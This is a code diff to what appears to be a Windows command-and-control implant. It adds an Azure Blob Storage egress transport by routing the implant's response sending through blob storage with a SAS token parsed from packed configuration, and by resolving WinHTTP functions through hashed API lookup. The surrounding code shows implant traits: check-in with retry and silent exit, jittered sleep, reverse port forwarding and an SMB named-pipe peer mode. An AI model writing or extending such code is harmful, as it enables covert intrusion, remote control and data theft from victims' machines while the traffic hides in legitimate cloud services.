@@ -26,6 +26,14 @@
 #include "transport_http.h"   // W3: http_post_response
 #endif
 
+#ifdef AZURE_BLOB_TRANSPORT
+#include "transport_azure_blob.h"   // P4-F: blob_post_response
+// The send path in this file only knows http_post_response; under the blob
+// transport the same call goes through the ats/sta REST relay. Defined after
+// the include so the header's real prototype stays visible to readers.
+#define http_post_response blob_post_response
+#endif
+
 // W-D2: rportfwd relay data plane (only compiled when rportfwd selected)
 #ifdef INCLUDE_RPFWD
 #include "rpfwd.h"
@@ -390,7 +398,7 @@ VOID resolve_apis(PINSTANCE inst) {
         inst->Win32.LookupAccountSidA   = (fnLookupAccountSidA)resolve_function(inst->Modules.Advapi32, H_LOOKUPACCOUNTSIDA);
     }
 
-#ifdef HTTP_TRANSPORT
+#if defined(HTTP_TRANSPORT) || defined(AZURE_BLOB_TRANSPORT)
     STK_WININET(_wininet);
     inst->Modules.Wininet = inst->Win32.LoadLibraryA(_wininet);
     if (inst->Modules.Wininet) {
@@ -402,6 +410,26 @@ VOID resolve_apis(PINSTANCE inst) {
         inst->Win32.InternetReadFile    = (fnInternetReadFile)resolve_function(inst->Modules.Wininet, H_INTERNETREADFILE);
         inst->Win32.InternetCloseHandle = (fnInternetCloseHandle)resolve_function(inst->Modules.Wininet, H_INTERNETCLOSEHANDLE);
         inst->Win32.InternetSetOptionA  = (fnInternetSetOptionA)resolve_function(inst->Modules.Wininet, H_INTERNETSETOPTIONA);
+    }
+#endif
+
+#if defined(AZURE_BLOB_TRANSPORT) && defined(USE_WINHTTP)
+    // P4-F: the blob transport's WinHTTP branch needs the winhttp.dll set
+    // resolved (the HTTP transport only needs it for the winhttp library
+    // choice, which is stamped USE_WINHTTP the same way).
+    STK_WINHTTP(_winhttp);
+    inst->Modules.Winhttp = inst->Win32.LoadLibraryA(_winhttp);
+    if (inst->Modules.Winhttp) {
+        inst->Win32.WinHttpOpen               = (fnWinHttpOpen)resolve_function(inst->Modules.Winhttp, H_WINHTTPOPEN);
+        inst->Win32.WinHttpConnect            = (fnWinHttpConnect)resolve_function(inst->Modules.Winhttp, H_WINHTTPCONNECT);
+        inst->Win32.WinHttpOpenRequest        = (fnWinHttpOpenRequest)resolve_function(inst->Modules.Winhttp, H_WINHTTPOPENREQUEST);
+        inst->Win32.WinHttpSendRequest        = (fnWinHttpSendRequest)resolve_function(inst->Modules.Winhttp, H_WINHTTPSENDREQUEST);
+        inst->Win32.WinHttpReceiveResponse    = (fnWinHttpReceiveResponse)resolve_function(inst->Modules.Winhttp, H_WINHTTPRECEIVERESPONSE);
+        inst->Win32.WinHttpQueryDataAvailable = (fnWinHttpQueryDataAvailable)resolve_function(inst->Modules.Winhttp, H_WINHTTPQUERYDATAAVAILABLE);
+        inst->Win32.WinHttpReadData           = (fnWinHttpReadData)resolve_function(inst->Modules.Winhttp, H_WINHTTPREADDATA);
+        inst->Win32.WinHttpCloseHandle        = (fnWinHttpCloseHandle)resolve_function(inst->Modules.Winhttp, H_WINHTTPCLOSEHANDLE);
+        inst->Win32.WinHttpSetOption          = (fnWinHttpSetOption)resolve_function(inst->Modules.Winhttp, H_WINHTTPSETOPTION);
+        inst->Win32.WinHttpAddRequestHeaders  = (fnWinHttpAddRequestHeaders)resolve_function(inst->Modules.Winhttp, H_WINHTTPADDREQUESTHEADERS);
     }
 #endif
 }
@@ -564,6 +592,43 @@ VOID parse_config(PINSTANCE inst, const BYTE* buf, DWORD len) {
     es_memcpy(inst->Smb.pipename, (PVOID)(buf + pos), smb_copy);
     inst->Smb.pipename[smb_copy] = 0;
     pos += smb_len;
+#endif
+
+#ifdef AZURE_BLOB_TRANSPORT
+    // P4-F blob tail: endpoint, container, sas — packed by esbuild.config_bytes
+    // in exactly this order. Distinct locals (bslen/bcopy) so an azure-only
+    // build (no HTTP/SMB tail) still compiles.
+    DWORD bslen, bcopy;
+
+    // Endpoint host ({account}.blob.core.windows.net)
+    if (pos + 4 > len) return;
+    bslen = (buf[pos] << 24) | (buf[pos+1] << 16) | (buf[pos+2] << 8) | buf[pos+3];
+    pos += 4;
+    if (pos + bslen > len) return;
+    bcopy = bslen < sizeof(inst->Blob.host)-1 ? bslen : sizeof(inst->Blob.host)-1;
+    es_memcpy(inst->Blob.host, (PVOID)(buf + pos), bcopy);
+    inst->Blob.host[bcopy] = 0;
+    pos += bslen;
+
+    // Container name
+    if (pos + 4 > len) return;
+    bslen = (buf[pos] << 24) | (buf[pos+1] << 16) | (buf[pos+2] << 8) | buf[pos+3];
+    pos += 4;
+    if (pos + bslen > len) return;
+    bcopy = bslen < sizeof(inst->Blob.container)-1 ? bslen : sizeof(inst->Blob.container)-1;
+    es_memcpy(inst->Blob.container, (PVOID)(buf + pos), bcopy);
+    inst->Blob.container[bcopy] = 0;
+    pos += bslen;
+
+    // Container-scoped SAS query string (leading '?' tolerated at use time)
+    if (pos + 4 > len) return;
+    bslen = (buf[pos] << 24) | (buf[pos+1] << 16) | (buf[pos+2] << 8) | buf[pos+3];
+    pos += 4;
+    if (pos + bslen > len) return;
+    bcopy = bslen < sizeof(inst->Blob.sas)-1 ? bslen : sizeof(inst->Blob.sas)-1;
+    es_memcpy(inst->Blob.sas, (PVOID)(buf + pos), bcopy);
+    inst->Blob.sas[bcopy] = 0;
+    pos += bslen;
 #endif
 }
 
@@ -939,8 +1004,9 @@ static BYTE* build_response_msg(PINSTANCE inst, const char* task_id,
 }
 
 // SMB-only builds have no egress channel; http_post_response lives in W3's
-// src/transport/http.cc. Stub it so non-HTTP builds still link.
-#if !defined(HTTP_TRANSPORT)
+// src/transport/http.cc (HTTP) or src/transport/azure_blob.cc (P4-F blob).
+// Stub it so non-egress builds still link.
+#if !defined(HTTP_TRANSPORT) && !defined(AZURE_BLOB_TRANSPORT)
 static BOOL http_post_response(PINSTANCE inst, BYTE* data, DWORD len,
                                BYTE** resp, DWORD* rlen) {
     (void)inst; (void)data; (void)len;
@@ -1121,7 +1187,7 @@ VOID agent_main(PINSTANCE inst) {
             return;
         }
     }
-#ifdef HTTP_TRANSPORT
+#if defined(HTTP_TRANSPORT) || defined(AZURE_BLOB_TRANSPORT)
     // Initial checkin with retry: 6 attempts, 5s between failures.
     // If all fail, exit silently (no point looping with full sleep interval).
     {
@@ -1440,7 +1506,7 @@ VOID agent_main(PINSTANCE inst) {
         // Alertable idle: SleepEx(interval + jitter, TRUE) — see core/sleep.cc.
         do_sleep(inst, inst->Config.sleep_ms);
     }
-#endif // HTTP_TRANSPORT
+#endif // HTTP_TRANSPORT / AZURE_BLOB_TRANSPORT
 
 #ifdef SMB_TRANSPORT
     // P1b SMB P2P path — blocking named-pipe serve loop (B1's src/transport/
